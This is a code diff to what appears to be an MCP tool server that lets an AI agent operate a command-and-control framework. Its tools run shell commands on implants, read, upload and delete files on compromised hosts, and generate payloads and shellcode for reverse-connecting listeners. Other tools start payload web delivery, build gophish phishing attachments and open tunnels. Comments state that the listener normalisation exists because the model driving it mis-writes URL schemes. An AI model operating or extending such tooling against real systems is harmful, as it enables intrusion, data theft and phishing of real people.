@@ -177,6 +177,52 @@ def _parse_headers(text: str) -> dict[str, str]:
     return headers
 
 
+# 服务端 listener 参数是 `protocol://connectAddress`，scheme 必须**正好**是监听器
+# 类型名（httpapi.isValidListenerType：websocket/tcp/kcp/dns/http-beacon/https-beacon/doh/oss），
+# 否则 findBinary 找不到模板，直接 400「未找到匹配的服务端文件」。模型习惯写 ws:// / http://，
+# 这里做一次别名归一化，免得每次生成载荷都因为 scheme 写法被打回。
+_LISTENER_SCHEME_ALIASES = {
+    "ws": "websocket",
+    "wss": "websocket",
+    "websocket": "websocket",
+    "tcp": "tcp",
+    "tcp4": "tcp",
+    "tcp6": "tcp",
+    "udp": "kcp",
+    "kcp": "kcp",
+    "dns": "dns",
+    "doh": "doh",
+    "http": "http-beacon",
+    "https": "https-beacon",
+    "beacon": "http-beacon",
+    "http-beacon": "http-beacon",
+    "https-beacon": "https-beacon",
+    "oss": "oss",
+}
+
+
+def _normalize_listener(raw: str) -> str:
+    """把 `ws://h:p` 这类常见写法归一化成服务端认的 `websocket://h:p`。
+
+    没有 `://` 或 scheme 不认识时原样返回（交给服务端给出准确错误，不瞎猜）。
+    """
+    text = (raw or "").strip()
+    if "://" not in text:
+        return text
+    scheme, rest = text.split("://", 1)
+    key = scheme.strip().lower()
+    target = _LISTENER_SCHEME_ALIASES.get(key)
+    if not target or target == key:
+        return text
+    return f"{target}://{rest}"
+
+
+def _normalize_listener_type(raw: str) -> str:
+    """监听器类型名归一化（ws→websocket 等），用于 add_listener。"""
+    key = (raw or "").strip().lower()
+    return _LISTENER_SCHEME_ALIASES.get(key, key)
+
+
 def _truncate(text: str, limit: int = 12000) -> str:
     if len(text) <= limit:
         return text
@@ -413,6 +459,15 @@ async def easyshell_exec_cmd(uid: str, command: str, timeout: int = 30) -> str:
     except ValueError as e:
         return str(e)
 
+    # 裸命令（whoami / dir / ipconfig）服务端只认内置动词（shell/cd/ps/pwd/download/
+    # screenshot/memory-exec/filecontent/clear），不补 `shell ` 前缀会被当成未知命令丢掉。
+    _VERBS = ("shell ", "cd ", "cd", "ps", "pwd", "download ", "screenshot",
+              "memory-exec ", "memory_exec ", "filecontent ", "clear")
+    cmd = command.strip()
+    if cmd and not any(cmd == v.strip() or cmd.startswith(v) for v in _VERBS):
+        cmd = "shell " + cmd
+    command = cmd
+
     before = await api.get("client/shell/getshellcontent", params={"uid": uid, "_t": int(time.time() * 1000)})
     base = (before.get("data") or "") if _ok(before) else ""
 
@@ -465,7 +520,10 @@ def _extract_new_output(base: str, full: str, command: str) -> str:
 
 @mcp.tool()
 async def easyshell_list_dir(uid: str, path: str) -> str:
-    """列出植入体目录（走 file/tree API，不创建 cmd.exe）。
+    """列出植入体目录（走 file v2 /client/file/list，不创建 cmd.exe）。
+
+    旧 /client/file/tree 已下线（返回 410 file_api_gone），必须走 v2 分页接口；
+    v2 一次最多回一页（limit 上限 2000），大目录按 nextOffset 续拉。
 
     Args:
         uid: 植入体 UID（完整 32 位，或唯一前缀）
@@ -476,59 +534,93 @@ async def easyshell_list_dir(uid: str, path: str) -> str:
         uid = await _resolve_uid(api, uid.strip())
     except ValueError as e:
         return str(e)
-    resp = await api.post(
-        "client/file/tree",
-        json_body={"uid": uid, "dirPath": path, "forceRefresh": True},
-        timeout=130,
-    )
+    try:
+        resp = await api.post(
+            "client/file/list",
+            json_body={
+                "uid": uid,
+                "dirPath": path,
+                "offset": 0,
+                "limit": 200,
+                "sortKey": "name",
+                "sortDir": "asc",
+                "forceRefresh": True,
+            },
+            timeout=130,
+        )
+    except Exception as e:  # noqa: BLE001 - 502/401 等 HTTP 异常必须原样看到
+        return f"列出失败: {e}"
     if not _ok(resp):
         return f"列出失败: {_err(resp)}"
     data = resp.get("data")
     items: list = []
+    total = 0
     if isinstance(data, dict):
-        items = data.get("entries") or data.get("items") or data.get("children") or []
+        items = data.get("entries") or []
+        total = data.get("total") or len(items)
     elif isinstance(data, list):
         items = data
     if not items:
         return f"目录为空或不存在: {path}"
-    lines = [f"{path} ({len(items)} 项):", ""]
+    lines = [f"{path} ({len(items)}/{total} 项):", ""]
     for f in items[:200]:
         if isinstance(f, dict):
-            name = f.get("name") or f.get("Name") or "?"
-            typ = str(f.get("type") or f.get("Type") or "").upper()
-            is_dir = typ == "D" or f.get("isDir") or f.get("IsDir")
-            size = f.get("size") or f.get("Size") or 0
+            name = f.get("name") or "?"
+            is_dir = str(f.get("type") or "").upper() == "D"
+            size = f.get("size") or f.get("sizeBytes") or 0
             mark = "D" if is_dir else "F"
-            lines.append(f"  [{mark}] {name}  {size}")
+            lines.append(f"  [{mark}] {name}  {size}  {f.get('modifiedTime') or ''}")
         else:
             lines.append(f"  {f}")
+    if isinstance(data, dict) and data.get("truncated"):
+        lines.append(f"\n...(目录已截断，total={total}，可加大 limit 或按 nextOffset 续拉)")
     return "\n".join(lines)
 
 
 @mcp.tool()
 async def easyshell_read_file(uid: str, path: str, max_bytes: int = 102400) -> str:
-    """读取植入体上的文本文件（走 file/filecontent API）。
+    """读取植入体上的文本文件（走 file v2 /client/file/read，base64 回包）。
+
+    旧 /client/file/filecontent 已下线（410 file_api_gone）；v2 单次最多 64 KiB，
+    超出时按 nextOffset 续读。
 
     Args:
         uid: 植入体 UID
         path: 完整文件路径，如 C:/result.txt
-        max_bytes: 最大返回字节
+        max_bytes: 最大返回字节（会被服务端夹到 64 KiB）
     """
     api = _get_api()
-    resp = await api.post(
-        "client/file/filecontent",
-        json_body={"uid": uid.strip(), "path": path},
-        timeout=300,
-    )
+    try:
+        resp = await api.post(
+            "client/file/read",
+            json_body={
+                "uid": uid.strip(),
+                "path": path,
+                "offset": 0,
+                "maxBytes": max(1, min(int(max_bytes), 64 << 10)),
+                "preview": True,
+            },
+            timeout=300,
+        )
+    except Exception as e:  # noqa: BLE001
+        return f"读取失败: {e}"
     if not _ok(resp):
         return f"读取失败: {_err(resp)}"
-    content = resp.get("content") or ""
-    if not content:
+    data = resp.get("data") or {}
+    b64 = data.get("content") or ""
+    if not b64:
         return "(空文件)"
-    raw = content.encode("utf-8", errors="replace")
-    if len(raw) > max_bytes:
-        return raw[:max_bytes].decode("utf-8", errors="replace") + f"\n...(截断，共 {len(raw)} bytes)"
-    return content
+    try:
+        raw = base64.b64decode(b64)
+    except Exception as e:  # noqa: BLE001
+        return f"读取失败: base64 解码异常 {e}"
+    text = raw.decode("utf-8", errors="replace")
+    if data.get("truncated"):
+        text += (
+            f"\n...(截断，共 {data.get('fileSize')} bytes，"
+            f"nextOffset={data.get('nextOffset')})"
+        )
+    return _truncate(text)
 
 
 @mcp.tool()
@@ -972,21 +1064,31 @@ async def easyshell_upload_file(uid: str, local_path: str, remote_path: str) -> 
     if not p.is_file():
         return f"本地文件不存在: {local_path}"
     content = p.read_bytes()
-    resp = await api.upload_multipart(
-        "client/file/upload",
-        fields={"uid": uid, "uploadPath": remote_path},
-        file_field="file",
-        file_content=content,
-        filename=p.name,
-        timeout=600,
-    )
+    # uploadPath 传目录：服务端 target 归一化会在缺失文件名时补上，传完整路径同样兼容；
+    # 传目录可以避开「旧服务端目录/文件名/文件名」的重复拼接。
+    parent = remote_path.rsplit("/", 1)[0] if "/" in remote_path else remote_path
+    try:
+        resp = await api.upload_multipart(
+            "client/file/upload",
+            fields={"uid": uid, "uploadPath": parent},
+            file_field="file",
+            file_content=content,
+            filename=p.name,
+            timeout=600,
+        )
+    except Exception as e:  # noqa: BLE001 - 502/409 这类 HTTP 异常必须原样上抛，别当成成功
+        return f"上传失败（HTTP/网络异常）: {e}"
     if not _ok(resp):
         return f"上传失败: {_err(resp)}"
     data = resp.get("data") or {}
     upload_id = str(data.get("uploadId") or "")
-    base = f"已入队: {p.name} → {remote_path} (uid={uid}, uploadId={upload_id}, {data.get('totalBytes')} bytes)"
+    target = data.get("path") or remote_path
+    base = (
+        f"已入队: {p.name} → {target} "
+        f"(uid={uid}, uploadId={upload_id}, {data.get('totalBytes')} bytes)"
+    )
     if not upload_id:
-        return base + "\n警告: 未返回 uploadId，无法确认植入体是否收到"
+        return base + f"\n失败: 服务端没有返回 uploadId（{_err(resp) or resp}）"
     ok, detail = await _wait_upload_dispatch(api, uid, upload_id)
     if ok:
         return base + "\n上传完成: 文件已写入目标主机"
@@ -995,18 +1097,29 @@ async def easyshell_upload_file(uid: str, local_path: str, remote_path: str) -> 
 
 @mcp.tool()
 async def easyshell_delete_file(uid: str, path: str) -> str:
-    """删除植入体上的文件或目录。
+    """删除植入体上的文件或目录（走 file v2 /client/file/batch）。
+
+    旧 /client/file/delete 已下线（410 file_api_gone）。批量接口一条请求可带多个 op，
+    这里只发一条 delete；目标类型（文件/目录）由植入体按路径自行分派。
 
     Args:
         uid: 植入体 UID
         path: 完整路径
     """
     api = _get_api()
-    resp = await api.post(
-        "client/file/delete",
-        json_body={"uid": uid.strip(), "filePath": path},
-        timeout=130,
-    )
+    parent = path.rsplit("/", 1)[0] if "/" in path else path
+    try:
+        resp = await api.post(
+            "client/file/batch",
+            json_body={
+                "uid": uid.strip(),
+                "ops": [{"op": "delete", "path": path}],
+                "refreshPath": parent,
+            },
+            timeout=130,
+        )
+    except Exception as e:  # noqa: BLE001
+        return f"删除失败: {e}"
     if _ok(resp):
         return f"已删除: {path}"
     return f"删除失败: {_err(resp)}"
@@ -1949,7 +2062,7 @@ async def easyshell_add_listener(
     """
     api = _get_api()
     body = {
-        "type": listener_type.strip(),
+        "type": _normalize_listener_type(listener_type),
         "listenAddress": listen_address.strip(),
         "connectAddress": connect_address.strip(),
         "wsPath": ws_path,
@@ -2024,7 +2137,7 @@ async def easyshell_gen_payload(
     body = {
         "osType": os_type.strip(),
         "archType": arch_type.strip(),
-        "listener": listener.strip(),
+        "listener": _normalize_listener(listener),
         "pass": pass_phrase,
         "implantLang": implant_lang.strip() or "rust",
         "legacyUpx": legacy_upx,
@@ -2067,7 +2180,7 @@ async def easyshell_gen_shellcode(
     body = {
         "osType": os_type.strip(),
         "archType": arch_type.strip(),
-        "listener": listener.strip(),
+        "listener": _normalize_listener(listener),
         "pass": pass_phrase,
         "format": "bin",
         "sgn": use_sgn,
@@ -2108,7 +2221,7 @@ async def easyshell_start_webdelivery(
     """
     api = _get_api()
     body = {
-        "listener": listener.strip(),
+        "listener": _normalize_listener(listener),
         "os": os_name.strip(),
         "arch": arch.strip(),
         "port": str(port).strip(),
@@ -2199,7 +2312,7 @@ async def easyshell_gophish_build_attachment(
     api = _get_api()
     body = {
         "payloadType": payload_type.strip(),
-        "listener": listener.strip(),
+        "listener": _normalize_listener(listener),
         "architectures": [{
             "osType": os_type.strip(),
             "archType": arch_type.strip(),
@@ -3053,7 +3166,14 @@ async def site_tunnel_start(
         resp = await api.post("tunnel/site/start", json_body=body)
     except Exception as e:  # noqa: BLE001
         return f"创建失败 {api.base_url}: {e}"
-    if not _ok(resp):
+    # 服务端两种外壳都存在：{"status":200,...} 与 {"code":200,...}。只认 status 会把
+    # 「该 shell 已有 running 隧道（bind_port 被自动改到 31338）」这类成功响应当成失败。
+    if not (_ok(resp) or resp.get("code") == 200):
+        if str(resp.get("error") or "").find("invalid_bind_port") >= 0:
+            return (
+                "创建失败: invalid_bind_port（bind_port 不合法）—— 建议 bind_port=0 让服务端"
+                "自动分配；固定端口时要确认控制台侧该端口空闲"
+            )
         return f"创建失败: {_err(resp)}"
 
     data = resp.get("data") if isinstance(resp.get("data"), dict) else {}
